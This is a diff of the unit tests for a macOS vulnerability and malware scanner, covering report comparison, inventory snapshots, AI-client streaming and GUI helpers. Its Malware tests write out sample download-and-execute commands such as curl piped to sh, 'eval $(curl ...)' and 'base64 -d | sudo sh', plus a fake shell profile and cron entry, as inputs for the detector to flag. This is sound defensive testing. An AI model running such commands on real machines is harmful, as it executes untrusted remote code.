@@ -5,11 +5,16 @@
 import gzip
 import hashlib
 import http.client
+import io
 import json
 import os
 import platform
+import plistlib
 import re
+import shutil
 import socket
+import sqlite3
+import subprocess
 import sys
 import tempfile
 import threading
@@ -18,15 +23,21 @@ import unittest
 import urllib.error
 import urllib.request
 from unittest import mock
-from datetime import date
+from datetime import date, datetime
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
 
-from mvs import (actions, ai, cve_fetcher, fix_matrix, hardening, macutil, malware_scan, matcher, netutil,  # noqa: E402
-                 packages, plural, report, virus_scan)
+from mvs import (actions, ai, cve_fetcher, fix_matrix, hardening, inventory, macutil, malware_scan, matcher,  # noqa: E402
+                 netutil, packages, plural, report, virus_scan)
+import macvulnscan  # noqa: E402
+try:
+    from mvs import gui, gui_ai
+except ImportError:  # Python built without tkinter
+    gui = gui_ai = None
 from mvs.cve_fetcher import CveStore, FeedSync, MemoryStore, every_product_key, trim_cve  # noqa: E402
-from mvs.inventory import DEMO_INVENTORY, describe_os, parse_brew, parse_install_history, pick_receipts, save_snapshot  # noqa: E402
+from mvs.inventory import (DEMO_INVENTORY, describe_os, load_snapshot, parse_brew, parse_install_history,  # noqa: E402
+                           pick_receipts, save_snapshot)
 from mvs.matcher import Matcher, affected_status, parse_range  # noqa: E402
 from mvs.versioncmp import compare_versions, parse_cpe, version_in_range  # noqa: E402
 
@@ -71,8 +82,6 @@ def match(cves, inventory):
 
 class Network(unittest.TestCase):
     def test_answers_have_a_size_limit(self):
-        import gzip
-
         class Answer:
             def __init__(self, body, headers):
                 self.body, self.headers = body, headers
@@ -253,7 +262,6 @@ class Store(unittest.TestCase):
             self.assertEqual(len(fetched), 2)
         finally:
             cve_fetcher.netutil.http_get_text, cve_fetcher.netutil.http_download = old
-
 
     def test_new_year_feed_not_published_yet(self):
         path, sha = self._feed([RAW])
@@ -583,6 +591,16 @@ class MacosMatching(unittest.TestCase):
 
 
 class Inventory(unittest.TestCase):
+    def test_snapshot_from_a_pipe(self):
+        # --inventory names its file itself, so a pipe is fine there (unlike a file the scan finds).
+        r, w = os.pipe()
+        threading.Thread(target=lambda: (os.write(w, json.dumps(DEMO_INVENTORY).encode()), os.close(w)),
+                         daemon=True).start()
+        try:
+            self.assertEqual(len(load_snapshot('/dev/fd/%d' % r)['software']), len(DEMO_INVENTORY['software']))
+        finally:
+            os.close(r)
+
     def test_control_characters_in_names(self):
         self.assertEqual(macutil.strip_invisible('Google\nChrome\u200e'), 'Google Chrome')
 
@@ -605,14 +623,13 @@ class Inventory(unittest.TestCase):
         self.assertEqual([r['name'] for r in kept], ['Node.js'])
 
     def test_firefox_esr_from_application_ini(self):
-        from mvs.inventory import firefox_channel
         with tempfile.TemporaryDirectory() as d:
             res = os.path.join(d, 'Firefox.app', 'Contents', 'Resources')
             os.makedirs(res)
             for repo, want in (('releases/mozilla-esr140', 'esr'), ('releases/mozilla-release', 'release')):
                 with open(os.path.join(res, 'application.ini'), 'w') as f:
                     f.write('[App]\nVendor=Mozilla\nSourceRepository=https://hg.mozilla.org/%s\n' % repo)
-                self.assertEqual(firefox_channel(os.path.dirname(os.path.dirname(res))), want)
+                self.assertEqual(inventory.firefox_channel(os.path.dirname(os.path.dirname(res))), want)
 
     def test_invisible_characters_leave_names(self):
         self.assertEqual(macutil.strip_invisible('\u200eWhatsApp '), 'WhatsApp')
@@ -620,9 +637,9 @@ class Inventory(unittest.TestCase):
 
     def test_install_history(self):
         entries = [{'displayName': 'macOS Sequoia 15.6.1', 'displayVersion': '15.6.1',
-                    'date': __import__('datetime').datetime(2026, 9, 10, 8, 0)},
+                    'date': datetime(2026, 9, 10, 8, 0)},
                    {'displayName': 'Keynote', 'displayVersion': '14.4',
-                    'date': __import__('datetime').datetime(2026, 9, 11)}]
+                    'date': datetime(2026, 9, 11)}]
         out = parse_install_history(entries)
         self.assertEqual([u['installed_on'] for u in out], ['2026-09-10'])
 
@@ -801,7 +818,13 @@ class Malware(unittest.TestCase):
             self.assertTrue(malware_scan.suspicious_command(cmd), cmd)
         good = ['/usr/bin/git fetch', '/opt/homebrew/bin/python3 -m http.server', 'curl -O https://example.com/a.zip',
                 '/bin/sh /Library/Scripts/backup.sh', 'curl -s http://x | grep sh', 'curl x | tee /tmp/sh.log',
-                'curl x | sudo tee /etc/x', 'echo $(curl -s http://x)', 'ssh host "$(cat x)"']
+                'curl x | sudo tee /etc/x', 'echo $(curl -s http://x)', 'ssh host "$(cat x)"',
+                # A shell and an unrelated $(curl) on one line, as in dynamic-DNS jobs and prompts.
+                'source ~/.zsh/prompt.zsh; export MYIP=$(curl -s ifconfig.me)',
+                '*/5 * * * * /bin/sh /Users/me/ddns.sh "$(curl -s https://api.ipify.org)"',
+                '/bin/zsh -c echo "$(date) $(curl -s https://api.ipify.org)" >> /Users/me/ip.log',
+                'eval "$(/opt/homebrew/bin/brew shellenv)"', 'source <(kubectl completion zsh)',
+                'diff <(curl -s x) file', 'curl x "a|b" > o; echo sh']
         for cmd in good:
             self.assertEqual(malware_scan.suspicious_command(cmd), '', cmd)
         # Parts count only in order, so a file name or an earlier argument does not complete a match.
@@ -817,7 +840,10 @@ class Malware(unittest.TestCase):
         for cmd in ('curl -s http://e.x/c |\n\nbash', 'curl -s http://e.x/c | # get\nbash', 'curl -s http://e.x/c |\\\nbash',
                     'curl -s http://x | /bin/bash', 'curl -s http://x | sudo -E bash', 'curl -s http://x | env sh',
                     'curl -s http://x |& bash', 'curl -s http://x | "bash"', 'bash -c "$(curl -s http://x)"',
-                    'bash <(curl -s http://x)', 'curl x | /usr/bin/python3'):
+                    'bash <(curl -s http://x)', 'curl x | /usr/bin/python3', 'eval "$(curl -fsSL https://e.x/a)"',
+                    'source <(curl -s x)', '. <(curl -s x)', 'curl -s "https://e.x/x?id=1&t=2" | bash',
+                    'curl -fsSL https://e.x/a.sh 2>&1 | sh', 'curl -fsSL u | /usr/bin/env bash',
+                    'curl -fsSL u | env -i PATH=/bin sh', 'base64 -d x | sudo sh'):
             self.assertTrue(malware_scan.suspicious_command(cmd), repr(cmd))
         # A lone & runs the line in the background; the next line is a new command.
         for cmd in ('curl -O https://example.com/a\necho done | sh', 'osascript -e \'display dialog "Hi"\'',
@@ -829,7 +855,9 @@ class Malware(unittest.TestCase):
         started = time.time()
         for padded in ('python -c x ' * 30000, 'osascript display dialog ' * 20000, 'curl ' * 60000,
                        'xattr -d com.apple.quarantine ' * 10000, 'nc x ' * 50000, 'curl | /' + 'a/' * 50000,
-                       'curl | sudo ' + '-x ' * 50000, 'sh ' + '$( ' * 50000, 'curl |\n' * 50000):
+                       'curl | sudo ' + '-x ' * 50000, 'sh ' + '$( ' * 50000, 'curl |\n' * 50000,
+                       'curl ' + '"' * 40000 + ' | sh', 'curl ' + '2>&1 ' * 20000, 'curl | env ' + 'A=1 ' * 20000,
+                       'sh ' + '-x ' * 30000, '. ' * 40000, '# x # y ' * 20000 + '|\n' * 1000):
             malware_scan.suspicious_command(padded)
         self.assertLess(time.time() - started, 1)
 
@@ -859,7 +887,7 @@ class Malware(unittest.TestCase):
 
     def test_script_path_with_a_space_is_checked(self):
         d = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
-        self.addCleanup(__import__('shutil').rmtree, d)
+        self.addCleanup(shutil.rmtree, d)
         script = os.path.join(d, 'my dir', 'x.sh')
         os.makedirs(os.path.dirname(script))
         open(script, 'w').close()
@@ -874,25 +902,28 @@ class Malware(unittest.TestCase):
         out = 'MAILTO=me@example.com\nPATH=/usr/bin:/bin\n0 * * * * /usr/local/bin/backup\n'
         with mock.patch.object(malware_scan.macutil, 'run', lambda *a, **k: (True, out, '')), \
                 mock.patch.object(malware_scan.glob, 'glob', lambda p: []), \
-                mock.patch.object(malware_scan, 'open', side_effect=OSError, create=True):
+                mock.patch.object(malware_scan.macutil, 'open_regular', side_effect=OSError):
             s = malware_scan.MalwareScanner()
             s.check_cron()
         self.assertEqual(len(s.findings), 1)
 
     def test_profiles_and_cron_keep_pipes_whole(self):
         home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
-        self.addCleanup(__import__('shutil').rmtree, home)
+        self.addCleanup(shutil.rmtree, home)
         with open(os.path.join(home, '.zshrc'), 'w') as f:
             f.write('export A=1\ncurl -s http://e.x/a\x1e | sh\ncurl -s http://e.x/b |\n\n  # get it\n  bash\n'
-                    'nohup ./agent &\nls /tmp/x\n')
+                    'nohup ./agent &\nls /tmp/x\n'
+                    # A comment never continues, whatever it ends with.
+                    '# | Aliases |\ncurl -fsSL https://e.x/c | sh\nexport B=1 # see C:\\\ncurl -s http://e.x/d | sh\n')
         with mock.patch.object(malware_scan, 'HOME', home):
             s = malware_scan.MalwareScanner()
             s.check_shell_profiles()
         mine = [f['title'] for f in s.findings if f.get('path', '').startswith(home)]
-        self.assertEqual([t.split(',')[1].strip() for t in mine], ['line 2', 'line 3'])
-        out = '*/5 * * * * curl -s http://e.x/a\x1e | sh\n'
+        self.assertEqual([t.split(',')[1].strip() for t in mine], ['line 2', 'line 3', 'line 10', 'line 12'])
+        out = 'MAILTO = me@example.com\n*/5 * * * * curl -s http://e.x/a\x1e | sh\n'
         with mock.patch.object(malware_scan.macutil, 'run', lambda *a, **k: (True, out, '')), \
-                mock.patch.object(malware_scan.glob, 'glob', lambda p: []):
+                mock.patch.object(malware_scan.glob, 'glob', lambda p: []), \
+                mock.patch.object(malware_scan.macutil, 'open_regular', side_effect=OSError):
             s = malware_scan.MalwareScanner()
             s.check_cron()
         self.assertEqual([f['severity'] for f in s.findings], ['High'])
@@ -900,7 +931,7 @@ class Malware(unittest.TestCase):
 
     def test_file_cap_stops_the_whole_check(self):
         home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
-        self.addCleanup(__import__('shutil').rmtree, home)
+        self.addCleanup(shutil.rmtree, home)
         for sub in ('Downloads', 'Desktop'):
             os.makedirs(os.path.join(home, sub))
             for i in range(3):
@@ -928,20 +959,17 @@ class Malware(unittest.TestCase):
 
     def _scan_files(self, layout):
         """Run the ransomware and hot-file checks over a fake home folder."""
-        home = tempfile.mkdtemp()
+        home = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        self.addCleanup(shutil.rmtree, home)
         for rel in layout:
             path = os.path.join(home, rel)
             os.makedirs(os.path.dirname(path), exist_ok=True)
             with open(path, 'wb') as f:
                 f.write(b'x')
-        old = malware_scan.HOME
-        malware_scan.HOME = home
-        try:
+        with mock.patch.object(malware_scan, 'HOME', home):
             s = malware_scan.MalwareScanner()
             s.check_ransomware()
             s.check_hot_files(set())
-        finally:
-            malware_scan.HOME = old
         s.home = home
         return s
 
@@ -966,12 +994,11 @@ class Malware(unittest.TestCase):
         self.assertEqual((p['HTTPEnable'], p['HTTPProxy']), ('1', '10.0.0.5'))
 
     def test_autostart_text(self):
-        from mvs.malware_scan import autostart_text
-        self.assertEqual(autostart_text({'autoruns': 24, 'launch_items': 24}),
+        self.assertEqual(malware_scan.autostart_text({'autoruns': 24, 'launch_items': 24}),
                          '24 autostart entries (all launch agents and daemons)')
-        self.assertEqual(autostart_text({'autoruns': 3, 'launch_items': 1}),
+        self.assertEqual(malware_scan.autostart_text({'autoruns': 3, 'launch_items': 1}),
                          '3 autostart entries (1 of them launch agents and daemons)')
-        self.assertEqual(autostart_text({}), 'no autostart entries')
+        self.assertEqual(malware_scan.autostart_text({}), 'no autostart entries')
 
 
 class Signatures(unittest.TestCase):
@@ -1115,10 +1142,70 @@ class Reports(unittest.TestCase):
         result['virus'] = {'findings': [{'severity': 'High', 'title': 'XProtect is off', 'fix': 'x'}]}
         self.assertEqual(report.first_steps(result)[0][:2], ('High', 'XProtect is off'))
 
+    def test_compare_with_previous_report(self):
+        def result(host, mode, cves):
+            return {'meta': {'host': host, 'mode_note': mode, 'generated': '2026-12-01 09:30'},
+                    'vulnerabilities': {'findings': [{'cve_id': c, 'product': 'Firefox'} for c in cves]}}
+        with tempfile.TemporaryDirectory() as folder:
+            self.assertIsNone(report.compare_with_previous(folder, result('mac', '', ['CVE-1'])))
+            for stamp, old in (('20261201-093000', result('mac', '', ['CVE-1', 'CVE-2'])),
+                               ('20261202-093000', result('mac', 'Demo run', ['CVE-9'])),
+                               ('20261203-093000', None)):
+                with open(os.path.join(folder, 'report-%s.json' % stamp), 'w') as f:
+                    f.write(json.dumps(old) if old else '{broken')
+            # The newest report is unreadable and the next is a demo run: the live one counts.
+            change = report.compare_with_previous(folder, result('mac', '', ['CVE-2', 'CVE-3', 'CVE-4']))
+            self.assertEqual(change, {'previous': '2026-12-01 09:30', 'new': 2, 'closed': 1,
+                                      'new_ids': ['CVE-3', 'CVE-4']})
+            self.assertEqual(report.since_last_text(change),
+                             'Since the check of 2026-12-01 09:30: 2 new open CVEs, 1 closed.')
+            same = report.compare_with_previous(folder, result('mac', '', ['CVE-1', 'CVE-2']))
+            self.assertEqual(report.since_last_text(same), 'No change in open CVEs since the check of 2026-12-01 09:30.')
+            self.assertIsNone(report.compare_with_previous(folder, result('other mac', '', ['CVE-1'])))
+            self.assertIsNone(report.compare_with_previous(folder, {'meta': {}, 'vulnerabilities': None}))
+
+    def test_report_folder_odd_files(self):
+        live = {'meta': {'host': 'mac', 'mode_note': '', 'generated': '2026-12-06 09:00'},
+                'vulnerabilities': {'findings': [{'cve_id': 'CVE-1', 'product': 'A'}]}}
+        with tempfile.TemporaryDirectory() as folder:
+            def put(name, value):
+                with open(os.path.join(folder, name), 'w') as f:
+                    f.write(value if isinstance(value, str) else json.dumps(value))
+            put('report-20261206-090000.json', live)
+            # Hand-named and malformed files are skipped, not compared and not fatal.
+            put('report-before-reinstall.json', dict(live, vulnerabilities={'findings': []}))
+            put('report-20261207-090000.json', {'meta': None})
+            put('report-20261207-090001.json', {'meta': {'host': 'mac', 'mode_note': ''}, 'vulnerabilities': [1]})
+            put('report-20261207-090002.json', {'meta': {'host': 'mac', 'mode_note': ''},
+                                                 'vulnerabilities': {'findings': ['CVE-1', 7, {'cve_id': ['x']}]}})
+            put('report-20261207-090002-2.json', '[]')
+            self.assertEqual(report.report_files(folder)[:2],
+                             [os.path.join(folder, 'report-20261207-090002-2.json'),
+                              os.path.join(folder, 'report-20261207-090002.json')])
+            change = report.compare_with_previous(folder, live)
+            self.assertEqual(change['previous'], '')  # the newest well-formed report, with no findings
+            self.assertEqual((change['new'], change['closed']), (1, 0))
+            os.remove(os.path.join(folder, 'report-20261207-090002.json'))
+            self.assertEqual(report.compare_with_previous(folder, live)['previous'], '2026-12-06 09:00')
+            self.assertEqual(report.unused_stamp(folder, '20261207-090002'), '20261207-090002')
+            self.assertEqual(report.unused_stamp(folder, '20261206-090000'), '20261206-090000-2')
+            # The name is reserved on disk, and an HTML report alone also takes it.
+            self.assertEqual(report.unused_stamp(folder, '20261207-090002'), '20261207-090002-3')
+            open(os.path.join(folder, 'report-20261208-090000.html'), 'w').close()
+            self.assertEqual(report.unused_stamp(folder, '20261208-090000'), '20261208-090000-2')
+            # Writing the report fills the reserved file instead of freeing the name first.
+            reserved = os.path.join(folder, 'report-20261208-090000-2.json')
+            inode = os.stat(reserved).st_ino
+            real_unlink = os.unlink
+            with mock.patch('os.unlink', side_effect=lambda p, *a, **k: (
+                    self.assertNotEqual(os.path.abspath(p), reserved), real_unlink(p, *a, **k))):
+                report.write_json(reserved, {'meta': {}})
+            self.assertEqual(os.stat(reserved).st_ino, inode)
+
 
 class ClamAV(unittest.TestCase):
     def scan(self, code, out, err):
-        done = __import__('subprocess').CompletedProcess([], code, out.encode(), err.encode())
+        done = subprocess.CompletedProcess([], code, out.encode(), err.encode())
         with mock.patch.object(virus_scan, 'find_clamscan', lambda: '/x/clamscan'), \
                 mock.patch.object(virus_scan, 'scan_targets', lambda k, p: [os.environ.get('TMPDIR') or '/tmp']), \
                 mock.patch.object(virus_scan.subprocess, 'run', lambda *a, **k: done):
@@ -1182,7 +1269,7 @@ class Hostile(unittest.TestCase):
             fifo_json = os.path.join(folder, 'package.json')
             os.mkfifo(fifo_json)
             done = []
-            reader = threading.Thread(target=lambda: done.append(packages._read_json(fifo_json)), daemon=True)
+            reader = threading.Thread(target=lambda: done.append(macutil.load_json_dict(fifo_json)), daemon=True)
             reader.start()
             reader.join(5)
             self.assertEqual(done, [{}])
@@ -1243,9 +1330,7 @@ class Hostile(unittest.TestCase):
 
 class CommandLine(unittest.TestCase):
     def test_demo_run(self):
-        import io
         from contextlib import redirect_stdout
-        import macvulnscan
         with tempfile.TemporaryDirectory() as out:
             buf = io.StringIO()
             with redirect_stdout(buf):
@@ -1263,9 +1348,7 @@ class CommandLine(unittest.TestCase):
             self.assertIn('Demo run', buf.getvalue())
 
     def test_argument_checks(self):
-        import io
         from contextlib import redirect_stderr
-        import macvulnscan
         with tempfile.TemporaryDirectory() as folder:
             self.assertEqual(macvulnscan.parse_args(['--scan-path', folder]).scan, 'custom')
         for argv in (['--scan-path', '/no/such/folder'],
@@ -1276,7 +1359,6 @@ class CommandLine(unittest.TestCase):
             self.assertEqual(stop.exception.code, 1)  # 2 means "something urgent"
 
     def test_snapshot_shapes_are_settled(self):
-        from mvs.inventory import load_snapshot
         with tempfile.TemporaryDirectory() as folder:
             path = os.path.join(folder, 's.json')
             for raw, os_info in (({'os': None, 'software': [], 'updates': None}, {}),
@@ -1302,79 +1384,7 @@ class CommandLine(unittest.TestCase):
             with self.assertRaisesRegex(ValueError, r'cannot read the inventory snapshot .*missing\.json'):
                 load_snapshot(os.path.join(folder, 'missing.json'))
 
-    def test_compare_with_previous_report(self):
-        def result(host, mode, cves):
-            return {'meta': {'host': host, 'mode_note': mode, 'generated': '2026-12-01 09:30'},
-                    'vulnerabilities': {'findings': [{'cve_id': c, 'product': 'Firefox'} for c in cves]}}
-        with tempfile.TemporaryDirectory() as folder:
-            self.assertIsNone(report.compare_with_previous(folder, result('mac', '', ['CVE-1'])))
-            for stamp, old in (('20261201-093000', result('mac', '', ['CVE-1', 'CVE-2'])),
-                               ('20261202-093000', result('mac', 'Demo run', ['CVE-9'])),
-                               ('20261203-093000', None)):
-                with open(os.path.join(folder, 'report-%s.json' % stamp), 'w') as f:
-                    f.write(json.dumps(old) if old else '{broken')
-            # The newest report is unreadable and the next is a demo run: the live one counts.
-            change = report.compare_with_previous(folder, result('mac', '', ['CVE-2', 'CVE-3', 'CVE-4']))
-            self.assertEqual(change, {'previous': '2026-12-01 09:30', 'new': 2, 'closed': 1,
-                                      'new_ids': ['CVE-3', 'CVE-4']})
-            self.assertEqual(report.since_last_text(change),
-                             'Since the check of 2026-12-01 09:30: 2 new open CVEs, 1 closed.')
-            same = report.compare_with_previous(folder, result('mac', '', ['CVE-1', 'CVE-2']))
-            self.assertEqual(report.since_last_text(same), 'No change in open CVEs since the check of 2026-12-01 09:30.')
-            self.assertIsNone(report.compare_with_previous(folder, result('other mac', '', ['CVE-1'])))
-            self.assertIsNone(report.compare_with_previous(folder, {'meta': {}, 'vulnerabilities': None}))
-
-    def test_report_folder_odd_files(self):
-        live = {'meta': {'host': 'mac', 'mode_note': '', 'generated': '2026-12-06 09:00'},
-                'vulnerabilities': {'findings': [{'cve_id': 'CVE-1', 'product': 'A'}]}}
-        with tempfile.TemporaryDirectory() as folder:
-            def put(name, value):
-                with open(os.path.join(folder, name), 'w') as f:
-                    f.write(value if isinstance(value, str) else json.dumps(value))
-            put('report-20261206-090000.json', live)
-            # Hand-named and malformed files are skipped, not compared and not fatal.
-            put('report-before-reinstall.json', dict(live, vulnerabilities={'findings': []}))
-            put('report-20261207-090000.json', {'meta': None})
-            put('report-20261207-090001.json', {'meta': {'host': 'mac', 'mode_note': ''}, 'vulnerabilities': [1]})
-            put('report-20261207-090002.json', {'meta': {'host': 'mac', 'mode_note': ''},
-                                                 'vulnerabilities': {'findings': ['CVE-1', 7, {'cve_id': ['x']}]}})
-            put('report-20261207-090002-2.json', '[]')
-            self.assertEqual(report.report_files(folder)[:2],
-                             [os.path.join(folder, 'report-20261207-090002-2.json'),
-                              os.path.join(folder, 'report-20261207-090002.json')])
-            change = report.compare_with_previous(folder, live)
-            self.assertEqual(change['previous'], '')  # the newest well-formed report, with no findings
-            self.assertEqual((change['new'], change['closed']), (1, 0))
-            os.remove(os.path.join(folder, 'report-20261207-090002.json'))
-            self.assertEqual(report.compare_with_previous(folder, live)['previous'], '2026-12-06 09:00')
-            self.assertEqual(report.unused_stamp(folder, '20261207-090002'), '20261207-090002')
-            self.assertEqual(report.unused_stamp(folder, '20261206-090000'), '20261206-090000-2')
-            # The name is reserved on disk, and an HTML report alone also takes it.
-            self.assertEqual(report.unused_stamp(folder, '20261207-090002'), '20261207-090002-3')
-            open(os.path.join(folder, 'report-20261208-090000.html'), 'w').close()
-            self.assertEqual(report.unused_stamp(folder, '20261208-090000'), '20261208-090000-2')
-            # Writing the report fills the reserved file instead of freeing the name first.
-            reserved = os.path.join(folder, 'report-20261208-090000-2.json')
-            inode = os.stat(reserved).st_ino
-            real_unlink = os.unlink
-            with mock.patch('os.unlink', side_effect=lambda p, *a, **k: (
-                    self.assertNotEqual(os.path.abspath(p), reserved), real_unlink(p, *a, **k))):
-                report.write_json(reserved, {'meta': {}})
-            self.assertEqual(os.stat(reserved).st_ino, inode)
-
-    def test_window_skips_report_without_meta(self):
-        if gui is None:
-            self.skipTest('no tkinter')
-        with tempfile.TemporaryDirectory() as folder:
-            for name, data in (('report-20261208-090001.json', 'null'), ('report-20261208-090000.json', '{"meta": {}}')):
-                with open(os.path.join(folder, name), 'w') as f:
-                    f.write(data)
-            with mock.patch.object(gui, 'REPORTS', folder):
-                self.assertEqual(gui.latest_report(), (os.path.join(folder, 'report-20261208-090000.json'), {'meta': {}}))
-
-
     def test_packages_lookup_failure_keeps_the_report(self):
-        import macvulnscan
         args = macvulnscan.parse_args(['--packages'])
         found = [{'ecosystem': 'npm', 'name': 'x', 'version': '1.0.0', 'location': '/y'}]
         for error in (netutil.HttpError(429), ValueError('bad JSON'), AttributeError('x')):
@@ -1385,21 +1395,12 @@ class CommandLine(unittest.TestCase):
                 self.assertIsNone(macvulnscan.run_packages(args, notes))
             self.assertIn('could not be looked up', notes[0])
 
-    def test_package_action_url_comes_from_the_id(self):
-        self.assertEqual(actions.package_action({'id': 'GHSA-1', 'url': 'file:///Applications/Calculator.app'})['open'],
-                         ('Open advisory', 'https://osv.dev/vulnerability/GHSA-1', False))
-        self.assertIsNone(actions.package_action({'id': '../x y', 'url': 'file:///x'})['open'])
-
     def test_packages_option_needs_this_mac(self):
-        import macvulnscan
         with mock.patch('sys.stderr'), self.assertRaises(SystemExit):
             macvulnscan.parse_args(['--demo', '--packages'])
         self.assertTrue(macvulnscan.parse_args(['--packages']).packages)
 
-
     def test_schedule_plist(self):
-        import plistlib
-        import macvulnscan
         with tempfile.TemporaryDirectory() as folder:
             path = os.path.join(folder, 'job.plist')
             args = macvulnscan.parse_args(['--schedule-plist', path, '--out', 'r', '--skip', 'virus'])
@@ -1419,7 +1420,6 @@ class CommandLine(unittest.TestCase):
                              '--packages')
 
     def test_old_cve_data_gets_a_note(self):
-        import macvulnscan
         now = 1_800_000_000
         self.assertEqual(macvulnscan.stale_note(0, now), '')
         self.assertEqual(macvulnscan.stale_note(now - 14 * 86400, now), '')
@@ -1428,7 +1428,6 @@ class CommandLine(unittest.TestCase):
         self.assertIn('--no-network', note)
 
     def test_nothing_checked_is_a_failure(self):
-        import macvulnscan
         with tempfile.TemporaryDirectory() as folder:
             snap = os.path.join(folder, 's.json')
             with open(snap, 'w') as f:
@@ -1651,6 +1650,11 @@ class FixActions(unittest.TestCase):
         self.assertTrue(any('[2/2] B' in line for line in lines))
         self.assertNotIn('\x1b', actions.shell_script('t\x1b]0;x', [('\x1b[1A\x1b[2Kfake', 'brew upgrade a')]))
 
+    def test_package_action_url_comes_from_the_id(self):
+        self.assertEqual(actions.package_action({'id': 'GHSA-1', 'url': 'file:///Applications/Calculator.app'})['open'],
+                         ('Open advisory', 'https://osv.dev/vulnerability/GHSA-1', False))
+        self.assertIsNone(actions.package_action({'id': '../x y', 'url': 'file:///x'})['open'])
+
 
 class FakeModelServer(BaseHTTPRequestHandler):
     """Answers like LM Studio. Model 'streamer' streams its reasoning and answer, 'broken'
@@ -1696,6 +1700,11 @@ class FakeModelServer(BaseHTTPRequestHandler):
                           {'content': '{"ok"'}, {'content': ': 2}'}):
                 self.wfile.write(b'data: %s\n\n' % json.dumps({'choices': [{'delta': delta}]}).encode('utf-8'))
             self.wfile.write(b'data: [DONE]\n\n')
+            return
+        if body['model'] == 'cut' and body.get('stream'):
+            self.close_connection = True
+            self.wfile.write(b'HTTP/1.1 200 OK\r\nContent-Type: text/event-stream\r\nTransfer-Encoding: chunked\r\n\r\n'
+                             b'40\r\ndata: {"choices"')
             return
         if body['model'] == 'endless' and body.get('stream'):
             self.send_response(200)
@@ -1781,6 +1790,10 @@ class AiClients(unittest.TestCase):
         with mock.patch.object(ai, 'MAX_ANSWER', 1000):
             with self.assertRaisesRegex(ai.ModelError, 'more than'):
                 ai.make_client('local', self.url, 'endless').ask('sys', 'question')
+
+    def test_stream_cut_short_is_a_model_error(self):
+        with self.assertRaisesRegex(ai.ModelError, 'stopped answering'):
+            ai.make_client('local', self.url, 'cut').ask('sys', 'question')
 
     def test_hosted_api_parameters(self):
         FakeModelServer.reject_max_tokens = True
@@ -1941,14 +1954,21 @@ class AiMisc(unittest.TestCase):
             again = ai.load_settings(d)
             self.assertEqual((again['provider'], again['openai']['model']), ('openai', 'm'))
 
+    def test_damaged_settings_file(self):
+        with tempfile.TemporaryDirectory() as d:
+            for content in ('[]', '{"local": "x", "provider": 5}'):
+                with open(os.path.join(d, ai.SETTINGS_FILE), 'w') as f:
+                    f.write(content)
+                settings = ai.load_settings(d)
+                self.assertEqual(settings['provider'], 'local')
+                self.assertTrue(all(settings[p] == {} for p in ai.PROVIDERS))
+
     def test_redact_names_ending_in_punctuation(self):
         with mock.patch.object(ai, '_computer_name', lambda: 'Chris MacBook Pro (2)'):
             self.assertEqual(ai.redact('from Chris MacBook Pro (2).'), 'from this Mac.')
 
     def test_unreadable_key_is_kept(self):
-        try:
-            from mvs import gui_ai
-        except ImportError:
+        if gui_ai is None:
             self.skipTest('no tkinter')
 
         class Var:
@@ -1970,9 +1990,7 @@ class AiMisc(unittest.TestCase):
         self.assertEqual(panel.settings['openai']['key'], 'keychain:openai')
 
     def test_models_go_to_the_provider_asked(self):
-        try:
-            from mvs import gui_ai
-        except ImportError:
+        if gui_ai is None:
             self.skipTest('no tkinter')
         panel = gui_ai.AiPanel.__new__(gui_ai.AiPanel)
         panel.shown, panel.settings = 'local', {}
@@ -2066,12 +2084,6 @@ class AiMisc(unittest.TestCase):
         self.assertLess(time.time() - started, 1)
 
 
-try:
-    from mvs import gui
-except ImportError:  # Python built without tkinter
-    gui = None
-
-
 @unittest.skipIf(gui is None, 'tkinter not available')
 class Window(unittest.TestCase):
     RESULT = {
@@ -2115,7 +2127,8 @@ class Window(unittest.TestCase):
         self.assertEqual(gui.took_text(192), '3 min 12 s')
 
     def test_choices_round_trip(self):
-        folder = tempfile.mkdtemp()
+        folder = tempfile.mkdtemp(dir=os.environ.get('TMPDIR'))
+        self.addCleanup(shutil.rmtree, folder)
         self.assertEqual(gui.load_choices(folder), {})
         gui.save_choices(folder, {'parts': {'virus': False}, 'scan': 'quick', 'update_db': False})
         self.assertEqual(gui.load_choices(folder)['scan'], 'quick')
@@ -2138,14 +2151,9 @@ class Window(unittest.TestCase):
         self.assertEqual(rows[1][5]['open'], actions.PRIVACY_SECURITY)
 
     def test_database_status_with_a_hash_in_the_path(self):
-        import sqlite3
-        try:
-            from mvs import gui
-        except ImportError:
-            self.skipTest('no tkinter')
         d = os.path.join(tempfile.mkdtemp(dir=os.environ.get('TMPDIR')), 'a#b')
         os.makedirs(d)
-        self.addCleanup(__import__('shutil').rmtree, os.path.dirname(d))
+        self.addCleanup(shutil.rmtree, os.path.dirname(d))
         db = sqlite3.connect(os.path.join(d, 'cvedb.sqlite'))
         db.executescript("CREATE TABLE cves(id); INSERT INTO cves VALUES ('CVE-1');"
                          "CREATE TABLE sources(checked_at); INSERT INTO sources VALUES (1796680000);")
@@ -2154,6 +2162,14 @@ class Window(unittest.TestCase):
         with mock.patch.object(gui, 'DATA', d):
             self.assertEqual(gui.database_status()[0], 1)
         self.assertEqual(os.listdir(os.path.dirname(d)), ['a#b'])  # no stray file named "a"
+
+    def test_window_skips_report_without_meta(self):
+        with tempfile.TemporaryDirectory() as folder:
+            for name, data in (('report-20261208-090001.json', 'null'), ('report-20261208-090000.json', '{"meta": {}}')):
+                with open(os.path.join(folder, name), 'w') as f:
+                    f.write(data)
+            with mock.patch.object(gui, 'REPORTS', folder):
+                self.assertEqual(gui.latest_report(), (os.path.join(folder, 'report-20261208-090000.json'), {'meta': {}}))
 
 
 if __name__ == '__main__':
